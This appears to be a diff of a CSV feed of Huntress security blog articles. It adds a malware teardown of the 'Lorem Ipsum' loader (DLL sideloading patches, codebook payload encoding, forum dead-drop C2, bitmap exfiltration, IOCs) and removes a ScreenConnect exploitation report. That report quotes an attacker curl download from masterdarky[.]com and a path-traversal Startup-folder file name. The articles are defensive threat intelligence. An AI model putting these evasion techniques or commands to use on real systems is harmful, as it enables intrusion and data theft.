@@ -1,4 +1,285 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text,Source Type,Sources In Story,Text Status
+5822eb6d6a1b,5822eb6d6a1b,2026-12-16 14:00 UTC,General Security News,Huntress,Huntress Blog,Endpoint Security; File Security,Article,Inside the Lorem Ipsum Loader,https://www.huntress.com/blog/inside-lorem-ipsum-loader,"To receive the archive, the request needs a fresh session ID from the attackers' /first_allow_host endpoint","Background
+
+In part one of this two-part blog series, we walked a ClickFix intrusion end to end: from a fake Cloudflare check pasted into a terminal, to a human operator escalating to SYSTEM. But we deliberately held back the malware itself, because it deserves its own teardown.
+
+What we covered in part one was a file called bin.exe. It is a genuine, currently downloadable commercial anti-spyware product, validly signed, that we pulled clean from the vendor's own installer and hash-matched to the victim's copy. But the malicious code was in a DLL sitting next to it, and the difference between that DLL and the vendor's own was a patched jump and a stubbed loader.
+
+This is a study in evasion by legitimacy, a Cloudflare verification to signed binaries dropping payloads. During the course of our analysis, we found a delivery server that fingerprints its own callers, a three-byte patch that turns a signed library into a loader, a payload encoded in the text of War and Peace, and a command-and-control (C2) channel dressed as bitmap images. Along the way, this investigation started to read less like a malware report and more like a spy novel, with a dead drop on a public forum, a codebook inside the payload, and a cipher older than the printing press.
+
+Figure 1: Breakdown of the evasion attempts employed by this sample of ""Lorem Ipsum""
+
+The Delivery Server Fingerprints Its Caller
+
+Before the malware, the loader arrived from cloudredirect[.]online through a /get_verify?i=<id> endpoint, and that endpoint behaves in a way that explains why this campaign is nearly invisible on public scanning services.
+
+A request without a valid session ID returns a decoy: A bare GET /get_verify, the kind a crawler, scanner or sandbox sends, returns a harmless PNG of the Chrome ""offline dino"". We found that exact response served across roughly twenty delivery domains (scored by VirusTotal 0/61 every time). To receive the archive, the request needs a fresh session ID from the attackers' /first_allow_host endpoint.
+
+The mechanics were reproducible against any live node in this campaign. The lure page is a thin client: it calls /first_allow_host, which issues a fresh numeric session ID and hands back the ClickFix script body with REPLACE_SERVER, REPLACE_ID and REPLACE_RAY placeholders for the page to substitute. Only then does /get_verify?i=<fresh id>&a=<AD domain>&b=<join status> return the malware loader. The gate is the freshness of the ID, not the victim's identity: a stale i= returns HTTP 400, an ID issued seconds earlier returns the full package to anyone. At the time of investigation, we were able to confirm 23 separate delivery domains in this campaign. Each had its own IP, with visible provider clustering on BlueVPS and Clouvider space. Each domain also carried its own Let's Encrypt certificate issued within minutes of registration, sometimes in tight back-to-back batches across several domains, suggesting automated deployment of infrastructure.
+
+Figure 2: The attacker's gate to avoid showing up in public scanners or defenders' enumeration, requiring a live victim ID to receive payload
+
+The archive is not keyed to a particular victim; the ID just has to be recent. Every scanner, sandbox and crawler that has touched this endpoint got the dino and scored it clean. The payload only ever reaches a caller holding a valid, seconds-old ID, which in practice means a real victim.
+
+A Dodgy Library
+
+Going back to part one, the ClickFix payload extracts that archive, extracts it to a staging location, and executes bin.exe:
+
+Figure 3: bin.exe signature along with the sideloaded DLL's files
+
+The archive contained six files. Compared with the vendor's legitimate sample, every binary matched except cpulib.dll. Another file appeared to be the payload blob, Qx2PYf3KE
+
+cpulib.dll is a real open-source library (an LGPL CPU-virtualisation library the anti-spyware product legitimately ships with). We byte-diffed the trojanised copy against the clean vendor DLL of the identical size. But they differ by 1,209 bytes total, from two edits seen in the assembly:
+
+A RVA 0x204a (.text) a loader stub woven into a ~2,243-byte unused region B RVA 0x996f9 (.text) 3 bytes — the rel32 of one existing CALL instruction
+
+Patch A is the loader stub:
+
+Figure 4: Patch A, the code responsible for loading the malicious payload in malicious cpulib.dll (Left) vs the legitimate DLL (Right)
+
+Patch B is the hijack:
+
+Figure 5: Patch B, the modified jump instruction in malicious cpulib.dll (Left) vs the legitimate DLL (Right)
+
+Figure 6: How the patched jump redirects the execution flow into malicious code
+
+The patch does not add a section, import, or resource. It also leaves the file size and entry point unchanged. Only one retargeted call instruction turns a signed library into a loader. The stub is woven over the top of a dozen legitimate functions. It uses junk conditional jumps to hop over the original bytes, which remain in place. This both minimises the diff against a known-good copy and breaks a linear disassembler.
+
+After being called, the stub decodes the payload Qx2PYf3KE (we'll get into this later), then overwrites an entry in the host executable's Import Address Table (the slot for GetStartupInfoW) to point at the decoded payload. Because cpulib.dll is a static import of the signed host, the stub runs during process startup, and when the host's own C runtime calls GetStartupInfoW a moment later, execution lands in the payload with a clean call stack originating from the signed main executable. The stub does not call CreateThread or CreateRemoteThread, and it never jumps directly to the payload. Instead, execution reaches the payload through the host's normal startup flow, rather than through the injection techniques analysts more commonly encounter.
+
+One Kit, Four Ways In
+
+cpulib.dll is not the only binary this kit uses. We recovered three more sideloading pairs from this campaign, from both VirusTotal and the live delivery servers, and the interesting thing is that each one enters execution differently while sharing one design.
+
+Figure 7: The four sideloading pairs, their patch mechanics and their execution triggers.
+
+Each of the four sideloading pairs uses a different execution trigger. However, the trojanised DLLs have several similarities: they borrow the host's IAT, never add an import, never touch the exports, encode the payload in a separate file and leave the PE checksum stale. Every trojanised DLL still carries the vendor's original stored checksum while its computed checksum differs.
+
+Two of the builds deserve a closer look:
+
+The propsys build hooks the DLL entry point with a five-byte JMP into a new .cpoc section, which would normally leave a tell-tale patched prologue that a runtime memory scan could spot. It is self-healing: the stub carries the original five entry-point bytes inline, restores them before it chains onward, and tail-jumps back into the repaired entry point with the DLL-attach arguments reconstructed. After load, the entry point scans clean and the host is none the wiser. We confirmed the healing byte-for-byte against a pristine WinSxS baseline, where .text differed in exactly five bytes, and nothing else moved.
+
+The faultrep build goes after signing itself. Its authors lifted the genuine Microsoft Authenticode signature from the clean DLL and re-attached it, byte-for-byte, to the patched file. The certificate chain is real and validates; only the file hash inside the signature no longer matches. This means any tool that shows the signer name without verifying the hash reports the file as signed by Microsoft. The loader stub is dropped into the DLL's exception-unwind data, which damages the crash-recovery data for most of the DLL's functions. The patch also clears DYNAMIC_BASE, opting out of ASLR. This position-independent implant doesn't need that, and we can't say why it was done.
+
+One asymmetry from the static triage is worth flagging. Of the four DLLs bundled with the host, three returned ""known clean"" from reputation services and only cpulib.dll returned ""no record"". It is an obscure library reputation systems have never catalogued, so its absence is not proof of anything on its own. But in a bundle of four, the one the attacker patched is the one with no history. A side-load bundle where exactly one DLL has no reputation coverage is worth a second look.
+
+A Payload Written in War and Peace
+
+The payload blob, Qx2PYf3KE, has an entropy of 4.92 bits per byte, suggesting it's not encoded/encrypted even though it is. Looking at this further, it reads as gibberish English:
+
+7interesting werE Topics pRomisEd Resignation alone8 hIgh mornIng very eve2n gen5Uine r4epOrts ... untrY belIeved 8since r4efuseD eyeBrOws1 invinCible ...
+
+The odd capitalisation and stray digits look like noise, but they're doing a job: they make every word in the codebook unique. Understanding why takes a detour into one of my favourite topics: cryptography, and in this instalment is some old-fashioned cryptography.
+
+For most of the last few centuries, governments, armies and spies protected their secrets with codebooks. A codebook is simply a numbered list of words or phrases that both sides hold an identical copy of. To send a message, you look up each word and write down its number; to read one, you do the reverse, looking up each number and writing down the word. Without the book, the message is a meaningless string of numbers. Although the whole system's security rests on one thing: the enemy must never get hold of the codebook.
+
+Figure 8: Example of a codebook cipher used throughout history, exchanging words with numbers.
+
+This malware modernises that idea, and instead of words standing for numbers, here words stand for bytes. But for some reason instead of keeping the codebook secret, the codebook is sent in the same file as the message (whoops), as a form of security-by-obscurity typical of malware.
+
+The blob is split into two parts. The first is the codebook itself, a list of 294 words. A run of empty (null) bytes marks where it ends, and then the ciphertext begins: 7,512 words in a row. To decode it, the loader takes each word of the message, finds the identical word in the codebook, and uses its position in the list as the output byte. If the word is entry number 65 in the codebook, the output byte is 65. The match has to be exact, capitals and digits included, so obtain and obt1ain are different entries and decode to different bytes. Until every one of the 7,512 words found its matching byte, reconstructing the underlying payload.
+
+For the nerds, you may have spotted there were 294 words in the codebook, but there's only 256 values a byte can hold. It appears that was deliberate to throw us off the scent; only the first 256 are ever used, and the last 38 appear to be decoys.
+
+The vocabulary appears to be lifted from the opening of War and Peace (the scene at the Anna Pávlovna soirée: where proper nouns such as Kuragin, Buonapartes and Novosiltsev appear, though in the codebook, most of these names use altered spellings like BuonApartes and nOvoSiLtsev). There are only 248 distinct base words, so the generator produced the remaining codebook slots by respelling words with different capitalisation or an inserted digit, which pushes the token count past 256 needed.
+
+Decoded, the blob is a small stub with one last layer of defence: a self-decrypting 8-byte XOR (key gozaBRkd) that unwraps stage-2. The other three builds use the same machinery with different keys (WVjNODCQ, PvbyEBZm, and so on).
+
+Figure 9: ""Lorem Ipsum"" modern day codebook cipher, changing words for bytes
+
+Continuing on, Stage-2 is a small downloader, but the first thing it does is make sure it won't be watched. Many security products monitor programs by hooking ntdll.dll, the Windows layer that every program passes through to access anything sensitive. A common way for malware to bypass that monitoring is to create its own copy of ntdll in memory. Although this stager is a little more precise, it reads the clean copy from disk but copies only 24 bytes from one function: NtProtectVirtualMemory. That function can change a memory region's permissions, including making it executable so the malware can run the code it downloads.
+
+Then it resolves its C2; the stager does not hard-code its command servers. It fetches a member profile picture on a legitimate marketing forum (webmastersun[.]com) and reads the C2 hostnames out of a field in that profile, wrapped in [[ ]] delimiters:
+
+Figure 10: Ciphertext containing C2 domains on webmastersun[.]com
+
+The cipher is Atbash, one of the oldest known ciphers where each character is swapped for its mirror image in the alphabet (first for last, second for second-last, etc.). But again, modernising it with its own custom 64-character alphabet. Decoded, it yields externalfavicons[.]online fetchcatimages[.]online, the implant writes this config to its staging folder on the victim's machine, named after its bot ID. Searching VirusTotal for other URLs on the same forum turned up a second profile. It uses ;; delimiters, plain 26-letter Atbash and ! in place of dots, and decodes to greenpark-lake[.]com and forest-pet[.]com.
+
+Figure 11: Atbash decryption of the above ciphertext
+
+To be clear, the forums are not compromised, they are using legitimate infrastructure which is likely to bypass firewalls, easily updatable when downstream infrastructure gets removed and difficult to get taken down itself. We see this quite commonly but typically it goes through more well-known services like Steam. webmastersun[.]com is a legitimate 2012-era marketing forum, and the actor is simply a registered user abusing free-text profile fields.
+
+With the C2 domain in hand, the implant polls /photo/<uuid>.bmp, and the responses are real bitmaps – they just look a little odd.
+
+Figure 12: A C2 response rendered as an image (left) is visual noise; the header parses as a valid 24-bit BMP (right), but the pixel array is ciphertext.
+
+Rendered, they are noise, but the pixel array is the payload. Somewhere in that static, at a random position, the server tucks a small package. It opens with a 16-byte key, then a 16-byte marker, then the payload itself, scrambled with that key, then the same marker again to show where it ends ([KEY 16][DELIM 16][XOR(payload)][DELIM 16]). The implant scans the pixels for the markers, lifts out what's between them and unscrambles it. The key is the campaign UUID in its raw byte order; if you want to intercept and decrypt this data, the loader uses the same value as the malware's mutex, which is fairly easy to grab.
+
+Figure 13: Breakdown of the C2 messages masquerading as an image
+
+Side Note: A mutex is a named lock that Windows holds for as long as the process that created it is running. Programs normally use one to make sure only a single copy of themselves is running: on startup they try to create a mutex with a fixed name, and if it already exists, another copy is running, so they exit. This stager creates its mutex, named after the UUID, before it does anything else, so it never runs twice on the same machine.
+
+Interestingly, the carrier image is generated fresh each time: two of our own probes to the same URL came back at 39,210 and then 83,214 bytes, yet both decoded to the same four-byte payload, so the bitmap is assembled on demand rather than served from a static file. Next, and following from that, carrier size is completely decoupled from payload size. In the sandbox run, of 24 tasking responses, 22 were four-byte sleep commands wrapped in up to 139 KB of random pixels. One was assigned a new bot UUID, and exactly one carried an executable module. Finally, the beacon interval is via server command, not client logic.
+
+The One Module That Wasn't a Sleep Timer
+
+In our sandbox, we received only one ""Task"" payload; all tasking logic lives in this stage-3 module, delivered as a bitmap and executed in memory. The server builds the tasks separately for each infected machine. Rather than working out which victim it is running on, it arrives with that victim's ID already written into the bmp image's address (/photo/<bot ID>.bmp on the C2 domain).
+
+For each task, the module writes files to the binary's working directory with names consisting of eight random digits. It writes the task as a .txt and renames it to .txt.ps1 so the script never exists with a .ps1 extension while it is being written. This avoids file write detection logic. It then runs it with output redirected into a second .txt, reads that back as the job result, then deletes all the files. On the victim's workstation, this produced more than 20 separate tasks to execute a variety of different commands or drop further stages.
+
+Figure 14: A ""Lorem Ipsum"" task lifecycle, short-lived but effective
+
+The exfiltration path lives in this stage too, and it mirrors the inbound channel exactly. The module wraps the stolen data in the same [KEY 16][DELIM 16][XOR(payload)][DELIM 16] container, generates a valid 24-bit bitmap sized to fit it, splices the container in at a random offset, and POSTs the whole thing to /photo/upload/office/<uuid> with Content-Type: image/bmp.
+
+The Second Channel: A Loose End
+
+In part one, we flagged a second command and control channel; At 22:37:34, the original user-level implant ran a PowerShell job that started a windowless pythonw.exe running C:\Users\Public\python\client.py, pointed at forest-pet[.]com on port 443 with the same UUID the implant used everywhere. We never recovered that client.py: it was removed from the host before collection and isn't on VirusTotal. But we no longer need the file to understand what it was.
+
+Microsoft and Sophos have both since documented the same component in this campaign. The operator brings their own interpreter, a standard Python runtime downloaded from python.org and unpacked into a folder under C:\Users\Public\. They use it to run a custom client.py that opens an encrypted WebSocket connection to attacker infrastructure on 443 and identifies the host by UUID.
+
+This is a classic reverse tunnel. The victim connects out to the attacker's server, bypassing most firewall controls, and the operator sends their own traffic back down the connection to any internal host and port the victim host can reach, over what looks like ordinary encrypted web traffic. That fits what happened next. Three minutes after the tunnel came up, the server saw its first logon from the workstation's IP address (notably, the workstation ran no RDP client, no WinRM client and no Impacket process).
+
+A known family, an unreported branch
+
+This toolkit is Lorem Ipsum, first published by BlueVoyant in May 2026, covering trojanised Microsoft Teams installers, and a follow-up in June covering the pivot to ClickFix and TerminalFix lures. They attribute it with high confidence to Rapid Brigantine, a financially motivated group also tracked as Vanilla Tempest, DEV-0832 and Vice Society, whose post-exploitation chain (Supper, Oyster, MeowBackConn) ends in Rhysida ransomware.
+
+Two further reports have since covered the same campaign Microsoft's TerminalFix analysis (published August 28) describes the same fake Cloudflare lure pasted into Windows Terminal, complete with the ""I am not a robot – Cloudflare ID"" banner, along with similar PNG-steganography stagers, hourly scheduled-task persistence, and the pythonw.exe client.py reverse WebSocket tunnel. Sophos's STAC4924 report ties that TerminalFix activity to Lorem Ipsum and lists bin.exe → cpulib.dll, the exact pair that hit this victim, alongside the changepk/slc and WerFaultSecure/faultrep pairs we also examined. So the lure, the sideloading hosts and the tunnel are already on the public record.
+
+What hasn't been published is what's inside those DLLs and how this branch talks to its operator: the three-byte hijack and the loader stub, the War and Peace code book payload encoding, the bitmap C2 channel and the updated forum dead drop.
+
+Published (BlueVoyant)
+
+This branch
+
+letsdiskuss.com / digitalpoint.com dead drop
+
+webmastersun.com
+
+-=( … )=- delimiters
+
+[[ … ]] and ;; … ;;
+
+Lorem-ipsum word codebook for traffic
+
+Atbash over a custom base64url alphabet
+
+JFIF / JPEG carrier
+
+BMP
+
+/api/init/<uuid>
+
+/photo/<uuid>.bmp
+
+Microsoft binaries as side-load hosts
+
+A non-Microsoft host: ""NETGATE Spy Emergency""
+
+Mitigation Guidance and Remediations
+
+The files here rotate a lot and are going to be hard to write typical detections for, these are ordered by how well they survive the family's demonstrated rotation rate (three cpulib builds in three weeks, a fresh propsys every day or two).
+
+A stale PE checksum on a system or vendor DLL
+
+GET /photo/<uuid>.bmp returning a 24-bit, top-down bitmap
+
+A signed Microsoft executable running from C:\ProgramData\<backup vendor name>\ or a hidden folder in a user profile
+
+Eight-digit task filenames made only of the digits 0 to 7 ([0-7]{8}\.(txt|bat) and .txt.ps1)
+
+Conclusion
+
+This attack forges trust at every step. The lure relies on users trained by years of CAPTCHA checks to complete a ""verification"" without a second thought. The payload rides in on a signed, legitimate binary that sideloads a DLL nearly identical to the vendor's own. The payload is a list of oddly spelled English words; everything decoded from it runs in memory; the C2 replies are valid bitmaps, and the C2 addresses sit on a real forum's profile page. Each object, examined on its own, looks fine. The switch that turned a trusted library into a loader was a three-byte patched call.
+
+Codebooks, dead drops and Atbash belong in a wartime spy novel, not a modern malware loader, but in my opinion that's why it works: nobody is looking for tradecraft this old; and as for modern-day malware, it was kind of refreshing to reverse, although I do suspect an AI was still involved to get this creative. The irony is that they broke the first rule of a codebook by shipping it with the message, and Atbash is trivial to detect and reverse in todays day and age. So once that was decoded, the rest came apart layer by layer. But it's easily one of the most fun samples I've pulled apart in a while, and I doubt it's the last we'll see of this branch.
+
+Finally if you missed part 1 it's well worth a read to see how this malware was used to take a single pasted command all the way to SYSTEM and a stolen set of registry hives, likely getting ready deploy something with a lot more impact.
+
+Indicators of Compromise (IOCs)
+
+Disk and Memory Artifacts
+
+Item
+
+Description
+
+cpulib.dll
+
+SHA256: 07e74d98e8f3e5e6757d537bb3d0a8fd3410f8956d3b20b561f56b3c166d9b45
+
+Trojanized copy of a legitimate open-source CPU-virtualization library bundled with the anti-spyware product. It was patched to load the malicious payload.
+
+Qx2PYf3KE
+
+SHA256: 529ea16a0610324923f2eee1463ce7634e7d3d9bbcad5911bb622af96f432367
+
+Stage-2 payload blob (word-coded)
+
+SHA256: 0e75b3da134986cc28ba474d7da0801ab7f667e2dcdb7f17ab3057cff7cd9ea3
+
+Decoded stage-2 shellcode
+
+bin.exe
+
+SHA256: 2e9bc1f375a9ef303c034cb02b3c0365c8099c363c5369c1e5604afa3f74735e
+
+Clean, signed vendor binary (loader host); hunt on path/context, never hash alone
+
+slc.dll
+
+SHA256: 55dcbc51704a4267a704188e1327ca1116a3a1dda4129f605e87f3bcb89d7ee8
+
+Malicious DLL sideloaded by changepk.exe
+
+Propsys.dll
+
+SHA256: 9440b191b4bcf4e8e37d1888a7dac6bb5df4f6b32fc43974a7b1d27d2f3d6d92
+
+Trojanized DLL sideloaded by a legitimate host executable (SyncHost.exe)
+
+faultrep.dll
+
+SHA256: b5775fbfaada7c99403ea7c4c44ae1f737353e16d4e52928c291aae38547070b
+
+Trojanized DLL (invalid MS signature)
+
+Network / Infrastructure
+
+Item
+
+Description
+
+externalfavicons[.]online
+
+BMP C2 node (also serves PNG-stego payloads)
+
+fetchcatimages[.]online
+
+Failover C2 node
+
+yellow-tree[.]online
+
+BMP C2 node
+
+greenpark-lake[.]com
+
+C2 node
+
+forest-pet[.]com
+
+C2 node (second-channel server)
+
+hxxps://www[.]webmastersun[.]com/members/joseph-gordon[.]170884/
+
+Forum profile resolving externalfavicons + fetchcatimages
+
+hxxps://www[.]webmastersun[.]com/members/johnathanblake[.]168489/
+
+Forum profile resolving greenpark-lake + forest-pet
+
+GET /photo/<uuid>.bmp
+
+Image-carrier tasking channel
+
+GET /get_verify?i=<id>&a=<AD domain>&b=<joined>
+
+ClickFix delivery panel
+
+Mozilla/5.0 (...; rv:151.0) Gecko/20100101 Firefox/151.0
+
+User agent naming a non-existent Firefox version (also 143.0)
+
+Custom base64url alphabet ABC...xyz0123456789-.; XOR keys gozaBRkd, WVjNODCQ, PvbyEBZm, XkXDQuia, JIkMXetH",first-party,1,full
 f24b2b605d6b,747ae08aa600,2026-12-15 22:00 UTC,Vulnerabilities & Patching,Huntress,Huntress Blog,Vulnerability Management; Threat Intelligence; Endpoint Security; Server & Workload Protection,Article,Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET,https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet,"Background On December 8, Microsoft released fixes for a critical remote code execution vulnerability dubbed NemesIIS (CVE-2026-142748) impacting some websites running on the...","Acknowledgements: Special thanks to Mark O'Halloran, Olly Maxwell, Amelia Casley, Dray Agha, Harry Godridge, Jamie Dumas, Sam Proudfoot, Susannah Matt, Ethan Williams, Andrew Schwartz, and the entire Huntress SOC team for their contributions to this investigation and write-up.
 
 Background
@@ -4503,502 +4784,3 @@ Managed Security Awareness Training (SAT) helps your people recognize when to pa
 Figure 3: Example of BEC activity flagged by ITDR
 
 The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR.",first-party,1,full
-2282b1ac0cd8,890ee50f8873,2026-11-16 18:00 UTC,Vulnerabilities & Patching,Huntress,Huntress Blog,File Security; Vulnerability Management; Endpoint Security,Article,CVE-2026-84869 in ScreenConnect Exploited to Run Malicious Files on MSP Technician Accounts,https://www.huntress.com/blog/cve-2026-84869-screenconnect-technician-exploitation,"The malware, called SCKit, appears to be leveraging a vulnerable third-party extension on the server side of ScreenConnect and not directly exploiting CVE-2026-84869, but...","What Is CVE-2026-84869?
-
-ConnectWise disclosed CVE-2026-84869 on September 8, 2026, with a CVSS score of 9.9, and CISA added the CVE to its Known Exploited Vulnerabilities catalog on September 11. ConnectWise's advisory stated that in both Support and Access sessions, a guest could trigger file-transfer actions that the technician's host client processed without authorization or confirmation, including running the file with elevated rights. ConnectWise listed 26.6.5 as the fixed version for host clients and Access agents, and recommended removing the TransferFiles permission as an interim mitigation.
-
-Figure 1: CVE-2026-84869 file transfer spray campaign by the numbers
-
-In the days leading up to CVE-2026-84869's disclosure, Huntress stood up a Rapid Response to worm-like activity that spawned rogue ScreenConnect clients and dropped malicious VBScript files across several customer environments. On November 11, we stood up another Rapid Response to more worm-like activity where an attacker used Run commands on cloud-hosted panels to install rogue ScreenConnect clients and session-cookie relays on hundreds of managed endpoints. The malware, called SCKit, appears to be leveraging a vulnerable third-party extension on the server side of ScreenConnect and not directly exploiting CVE-2026-84869, but attempting to stage it as a ""relay trap"" for subsequent technician connections.
-
-This most recent activity is distinct from a separate campaign we reported on November 13 that planted unauthorized guest sessions disguised with crypto exchange names on more than 100 MSP ScreenConnect servers. While we did not observe the attacker using the unauthorized sessions in this manner, the crypto exchange names may be intended to lure a technician into opening the session and running a malicious file on their client.
-
-An MSP technician's workstation typically holds RMM consoles, saved credentials, and access to every customer, making it an exceptionally attractive target. When a technician joins a remote session, their ScreenConnect host client and the guest machine can exchange files. Normally, the technician decides what moves and what runs.
-
-A malicious guest exploiting CVE-2026-84869 can push a file to the technician's machine and get the technician's own client to run it. From the technician's view, no prompt appears. They only have to join the session, whether from an attacker-controlled machine or a real customer's support session that the attacker has slipped into as an extra guest.
-
-Huntress Observations
-
-A full compromise in 9 seconds
-
-On November 12, we observed a technician at one MSP using their ScreenConnect host client to join a blank-named Access session on the MSP's server. Here's what the process telemetry from the technician's workstation shows, in UTC:
-
-Time
-
-What happened
-
-16:46:20.7
-
-The host client runs a guest-pushed update_224ac089.bat from the client's Documents\...\Temp\ folder, with the argument xhsdf_wrwerhjf_shhdga
-
-16:46:21.7
-
-The script relaunches itself hidden through PowerShell and WScript.Shell
-
-16:46:22.2
-
-It decodes a Base64 Telegram bot token and chat ID and reports the new victim to the operator
-
-16:46:22.6
-
-Recon: reg query for the Windows product name and build, a check for an existing copy of its own client, and net session to test for admin rights
-
-16:46:23.9
-
-curl downloads hxxps://masterdarky[.]com/WindowsUpdate.msi to %TEMP%\wupdate_224ac089.msi
-
-16:46:25.8
-
-msiexec /a ... TARGETDIR=%LOCALAPPDATA%\wclient_224ac089 /qn unpacks the MSI as an administrative image, which leaves no install record
-
-16:46:26.2
-
-sc config seclogon start= auto and net start seclogon
-
-16:46:28.3
-
-runas /trustlevel:0x20000 and a PowerShell Start-Process launch the payload; csc.exe compiles a PowerShell Add-Type
-
-16:46:29.1
-
-WindowsUpdate.WindowsClient.exe ""h=masterdarky[.]com&p=8041&k=..."" starts: a rebranded ScreenConnect client connected to the attacker's relay
-
-Figure 2: The CVE-2026-84869 exploitation chain on a technician workstation on November 12, 2026
-
-The attacker now has their own remote-access client on the technician's machine that looks like legitimate ScreenConnect and named after Windows Update.
-
-The observed curl commands suggest that the attacker may have expected unreliable networks in their spraying attempts:
-
--A ""Mozilla/5.0"" --ssl-no-revoke --tlsv1.2 -f -L -C - --connect-timeout 20 --max-time 900 --retry 2 --speed-limit 2048 --speed-time 60
-
-The spray: hundreds of thousands of requests, waiting for someone to join
-
-How did that batch file reach the technician? On other MSPs' servers, we can see the delivery side in the server's own database.
-
-Across 42 MSP ScreenConnect servers between October 20 and November 16, attacker guests made 688,000 ""run file"" requests for files named update.bat or update_<8 hex>.bat from 29 source IP addresses. On the busiest server, 10 guest sessions from seven IPs made 70,414 requests over three weeks. The guests made repeated requests in case a technician happened to join.
-
-Figure 3: Guest ""run file"" requests for update.bat-style batch files per ScreenConnect server, anonymized
-
-The <8 hex> part of the file name looks like a payload or wave ID, not a per-victim ID. That's what ties the spray to the full compromise above: the exact file update_224ac089.bat was sprayed at five MSP ScreenConnect servers, starting within 2 seconds of each other at 16:03 UTC on November 12, 43 minutes before the compromise. Each server received it between 585 and 5,671 times, and three were still receiving it on November 16. The day before, the same sessions sprayed an earlier wave, update_c99a4b29.bat. We assess with high confidence that the spray operator and the masterdarky[.]com operator are the same.
-
-What the spray guests look like:
-
-blank session names or default-looking Windows hostnames
-
-a claimed guest client version matching the server's own build (25.8.3.9466 on the busiest server)
-
-no preview image, or a JPEG
-
-an empty guest public key on about half of the sessions on the busiest server
-
-All five sessions that sprayed update_224ac089.bat , and 27 spray sessions across 17 servers in total, have the session's Company property (CustomProperty1) set to crypto client. This is distinct from our previous reporting on crypto-exchange named decoys, which had this property left blank.
-
-Canary song: A test run on a second technician
-
-On November 13 at 01:49 UTC, a technician at another MSP joined a session presenting as a laptop. The guest, at 91.224.92[.]167, had been reconnecting to the MSP's server since late October, even after a technician queued it for uninstall. Two seconds after the technician joined, the guest pushed marker.txt. About three seconds after that, the technician's client ran it, and it opened in Notepad++. Nothing else followed until the host went offline 18 minutes later.
-
-A harmless text file that announces itself is a classic canary; it proves the exploit works against this target before anything real is sent. The same IP pushed marker.txt three times at a technician at a third MSP in late October, each time while that technician was connected. We don't know whether that client ran it. Unlike the spray, this guest looked like a real, named Windows machine with a non-empty key and screenshot, which would fit a person driving it by hand.
-
-This technician had also joined one of the unauthorized crypto-named guest sessions we were investigating about a minute earlier. While nothing came from that session, we mention it because it shows how close the two campaigns come in practice, targeting the same technician on the same vulnerable client inside a minute.
-
-Path traversal into a technician's Startup folder
-
-The most targeted activity we found happened in October, on one MSP's server. In three real support sessions technicians created for customers over multiple days, an attacker joined as an additional guest and asked the technician's client to run the following file:
-
-../../../AppData/Roaming/Microsoft/Windows/STARTM~1/Programs/Startup/Sync.bat
-
-If the client honored that path, it would drop a script into the technician's own Startup folder, where it would run at their next logon. Each push was sent while a different technician was connected (October 23, 24 and 27), from 193.26.115[.]63 and 57.128.131[.]66. Two of the technicians were on vulnerable Windows clients while the third used the Mac client, where a Windows Startup path failed.
-
-A near-miss
-
-On October 19, a guest at 91.224.92[.]83 (the same /24 as the canary IP) pushed Run-Lateral.bat seven times at a technician on a vulnerable 24.2 client. The closest push arrived 4.3 seconds after the technician disconnected, so nothing was delivered. We count this as a near-miss, not an exposure.
-
-On another server, a guest at 107.148.223[.]37 pushed svc_payload.cmd 207 times; the technician joined only after the last push.
-
-Figure 4: Spray activity per server and technician-exposure events, October 19 to November 16, 2026
-
-What should MSPs do?
-
-1. Patch technician clients now
-
-Update every technician's ScreenConnect host client to 26.6.5 or later, and any Access agents ConnectWise lists. Updating the server alone doesn't fix this, because the vulnerable code runs on the technician's machine. Your server's connection history records which client version each technician used. In the cases discussed in this post, many technicians were still on 22.x, 24.2 and 25.8 clients weeks after the fix shipped.
-
-If you can't patch today, remove the TransferFiles permission from roles and session groups, as ConnectWise advises.
-
-2. Hunt for exposure
-
-On the server (App_Data\Session.db, work on a copy), look for RanFiles (EventType 85) or SentFiles (86) events sent by a guest connection (ProcessType = 2), especially:
-
-repeated requests for update.bat / update_<8hex>.bat in blank-named sessions
-
-marker.txt, Run-Lateral.bat, svc_payload.cmd
-
-any path containing ../
-
-Then check whether a Host connection (ProcessType = 1) was open at that moment. That overlap is the exposure.
-
-On technician workstations, look for:
-
-ScreenConnect.WindowsClient.exe (or your branded client) running .bat, .cmd, .ps1, .vbs,.js, or .txt files from Documents\*\Temp\
-
-anything in %APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\ you didn't put there, especially Sync.bat
-
-folders named %LOCALAPPDATA%\wclient_<8hex> and files named %TEMP%\wupdate_<8hex>.msi
-
-WindowsUpdate.WindowsClient.exe or any ScreenConnect client whose command line points at a relay that isn't yours.
-
-Kill spray sessions by deleting blank-named guest sessions that keep asking to run update*.bat. They come back, so check again.
-
-3. If you find a hit
-
-Isolate the technician's workstation, then:
-
-Kill the rogue client and remove %LOCALAPPDATA%\wclient_<id> and the wupdate_<id>.msi.
-
-Set seclogon back to its normal start type.
-
-Rotate every credential that was reachable from that workstation: RMM, PSA, ScreenConnect, password vault, and customer admin accounts.
-
-Assume the attacker could see everything the technician could.
-
-4. Shrink the attack surface
-
-Restrict who can join sessions as a guest, and review guest-side permissions on Support sessions.
-
-Restrict access to your ScreenConnect web interface and installer downloads by IP or VPN where you can.
-
-Don't join unattended sessions you can't tie to a customer.
-
-Detection opportunities
-
-Process: Parent ScreenConnect.WindowsClient.exe → child cmd.exe / powershell.exe / wscript.exe / notepad*.exe, where the command line references \ScreenConnect\Temp\ or \<brand>\Temp\ and the parent's arguments contain RunFile.
-
-Process: msiexec.exe /a with TARGETDIR=%LOCALAPPDATA%\<prefix>_<8hex>, followed by runas /trustlevel:0x20000.
-
-Process: curl downloading an .msi from a script that a ScreenConnect host client started.
-
-Server: Guest-originated RanFiles with ../ traversal or a Startup path; high-volume RanFiles from one guest session.
-
-Network: Outbound ScreenConnect relay connections (often port 8041) on domains you don't own.
-
-Indicators of Compromise (IOCs)
-
-Item
-
-Description
-
-masterdarky[.]com
-
-Attacker ScreenConnect relay (port 8041) and payload host
-
-hxxps://masterdarky[.]com/WindowsUpdate.msi
-
-Stage-2 installer containing the rebranded ScreenConnect client
-
-f8871b1561d5c77c297378a7f49c84de52a01ff297395544f0e95d13ef972841
-
-WindowsUpdate.WindowsClient.exe, rogue ScreenConnect client (h=masterdarky[.]com&p=8041)
-
-%LOCALAPPDATA%\wclient_<8hex>\Windows Update Agent\WindowsUpdate.WindowsClient.exe
-
-Rogue client install path
-
